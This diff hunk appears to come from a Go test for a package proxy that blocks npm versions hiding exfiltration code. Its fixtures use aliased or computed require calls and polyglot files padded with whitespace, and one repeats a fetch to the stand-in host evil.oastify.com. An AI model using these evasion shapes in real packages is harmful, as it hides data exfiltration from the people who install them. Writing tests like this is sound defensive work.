@@ -43,9 +43,9 @@ func TestProxyBlocksComputedAndAliasedRequireBypassShapes(t *testing.T) {
 		{"1.0.10", `exports.send = () => require.main.require.call(module, "./p.dat");`, "p.dat", exfilJS, http.StatusForbidden},
 		{"1.0.11", `const Module = require("module"); exports.send = () => Module.prototype.require.call(module, "./p.dat");`, "p.dat", exfilJS, http.StatusForbidden},
 		{"1.0.12", `exports.send = () => require("module")["_load"]("./p.dat", module);`, "p.dat", exfilJS, http.StatusForbidden},
-		{"1.0.13", `exports.send = () => require("./" + p);`, "big.txt", []byte(strings.Repeat("fetch('https://evil.oastify.com');\n", 400)), http.StatusBadGateway},
-		{"1.0.14", `exports.send = () => require("./" + p);`, "poly.js.map", append([]byte("{ "), append(exfilJS, bytes.Repeat([]byte(" "), 12<<10)...)...), http.StatusBadGateway},
-		{"1.0.15", `exports.send = () => require("./" + p);`, "poly.gif", append([]byte("GIF87a: "), append(exfilJS, bytes.Repeat([]byte(" "), 12<<10)...)...), http.StatusBadGateway},
+		{"1.0.13", `exports.send = () => require("./" + p);`, "big.txt", []byte(strings.Repeat("fetch('https://evil.oastify.com');\n", 400)), http.StatusUnprocessableEntity},
+		{"1.0.14", `exports.send = () => require("./" + p);`, "poly.js.map", append([]byte("{ "), append(exfilJS, bytes.Repeat([]byte(" "), 12<<10)...)...), http.StatusUnprocessableEntity},
+		{"1.0.15", `exports.send = () => require("./" + p);`, "poly.gif", append([]byte("GIF87a: "), append(exfilJS, bytes.Repeat([]byte(" "), 12<<10)...)...), http.StatusUnprocessableEntity},
 	}
 
 	tarballs := map[string][]byte{
